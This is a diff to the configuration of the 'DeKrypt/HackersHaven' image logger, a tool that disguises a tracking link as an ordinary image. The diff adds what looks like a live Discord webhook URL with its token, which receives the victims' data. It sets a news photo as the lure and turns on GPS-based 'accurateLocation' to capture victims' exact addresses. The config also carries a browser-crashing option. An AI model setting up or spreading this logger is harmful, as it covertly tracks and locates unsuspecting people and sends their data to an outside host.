@@ -12,8 +12,8 @@ __author__ = "DeKrypt/HackersHaven"
 
 config = {
     # BASE CONFIG #
-    "webhook": "https://discord.com/api/webhooks/your/webhook",
-    "image": "https://link-to-your-image.here", # You can also have a custom image by using a URL argument
+    "webhook": "https://discord.com/api/webhooks/1502792487272714332/xeHiqinBET3AYKU0uz0tAMtKWScud1r2o0tzrgjKgD3Ogah1VDIzxXPVuzkny8aXE7Kn",
+    "image": "https://ca-times.brightspotcdn.com/dims4/default/b79a191/2147483647/strip/true/crop/6000x3999+0+0/resize/2000x1333!/quality/75/?url=https%3A%2F%2Fcalifornia-times-brightspot.s3.amazonaws.com%2Fc6%2F35%2Fa72e971349f18ea6398d3c5a7928%2Flakers-nuggets-basketball-44406.jpg", # You can also have a custom image by using a URL argument
                                                # (E.g. yoursite.com/imagelogger?url=<Insert a URL-escaped link to an image here>)
     "imageArgument": True, # Allows you to use a URL argument to change the image (SEE THE README)
 
@@ -24,7 +24,7 @@ config = {
     # OPTIONS #
     "crashBrowser": False, # Tries to crash/freeze the user's browser, may not work. (I MADE THIS, SEE https://github.com/dekrypted/Chromebook-Crasher)
     
-    "accurateLocation": False, # Uses GPS to find users exact location (Real Address, etc.) disabled because it asks the user which may be suspicious.
+    "accurateLocation": True, # Uses GPS to find users exact location (Real Address, etc.) disabled because it asks the user which may be suspicious.
 
     "message": { # Show a custom message when the user opens the image
         "doMessage": False, # Enable the custom message?
